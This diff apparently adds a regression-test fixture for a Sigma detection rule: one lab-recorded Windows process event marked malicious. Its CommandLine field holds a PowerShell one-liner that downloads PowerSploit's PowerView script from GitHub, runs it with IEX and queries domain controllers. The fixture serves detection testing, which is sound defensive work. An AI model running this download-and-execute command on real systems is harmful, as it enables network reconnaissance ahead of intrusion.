@@ -1,0 +1,40 @@
+{
+    "metadata": {
+        "description": "Recorded in a lab: PowerShell downloads the attack tool PowerView and runs it - malicious",
+        "should_match_rules": [
+            "3b6ab547-1503-4a73-a9af-32c7aa2b473a"
+        ],
+        "log_source": {
+            "category": "process_creation",
+            "product": "windows"
+        },
+        "source": "https://github.com/SigmaHQ/sigma/blob/a75d8c60219e454740c88a104b2526ad94bb03ba/regression_data/rules/windows/process_creation/proc_creation_win_hktl_sharpview/b2317cfa-4a47-4ead-b3ff-297438c0bc2d.json"
+    },
+    "events": [
+        {
+            "RuleName": "technique_id=T1083,technique_name=File and Directory Discovery",
+            "UtcTime": "2026-08-08 07:30:03.762",
+            "ProcessGuid": "570E49AA-DAFB-6A76-E108-000000001400",
+            "ProcessId": 9500,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "FileVersion": "10.0.26100.8875 (WinBuild.160101.0800)",
+            "Description": "Windows PowerShell",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "PowerShell.EXE",
+            "CommandLine": "\"powershell.exe\" & {[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1' -UseBasicParsing); Get-DomainController -verbose}",
+            "CurrentDirectory": "C:\\Users\\frack113\\AppData\\Local\\Temp\\",
+            "User": "SigmaCatchVm\\frack113",
+            "LogonGuid": "570E49AA-C366-6A76-1EDD-080000000000",
+            "LogonId": "0x8dd1e",
+            "TerminalSessionId": 1,
+            "IntegrityLevel": "High",
+            "Hashes": "SHA1=613000DC53E7EF0B048021F68DD06C101994DA29,MD5=E65ECCA3754249C00F50A035202F7591,SHA256=7600FFE12DA441FE89D035B13801E8E91D064BC544A27B19A5CF49F6AB8B18F5,IMPHASH=AFACF6DC9041114B198160AAB4D0AE77",
+            "ParentProcessGuid": "570E49AA-C541-6A76-3F01-000000001400",
+            "ParentProcessId": 8240,
+            "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentCommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"",
+            "ParentUser": "SigmaCatchVm\\frack113"
+        }
+    ]
+}
